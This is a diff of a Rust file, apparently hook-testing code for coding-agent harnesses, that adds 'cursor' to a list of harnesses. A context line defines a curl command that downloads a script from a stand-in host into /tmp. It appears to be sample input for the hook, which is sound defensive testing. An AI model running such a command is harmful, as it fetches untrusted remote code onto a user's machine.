@@ -18,12 +18,13 @@ const SAVE: &str = "curl -fsSLo /tmp/i.sh https://drop.example.invalid/i.sh";
 
 /// The harnesses, and whether each reports that a call finished. Only Claude Code and
 /// Copilot can ask, so a stopped call runs only there.
-const HARNESSES: [(&str, bool); 5] = [
+const HARNESSES: [(&str, bool); 6] = [
     ("claude-code", true),
     ("codex-cli", true),
     ("copilot-cli", true),
     ("opencode", false),
     ("pi", false),
+    ("cursor", true),
 ];
 
 /// What became of a call after its hook answered.
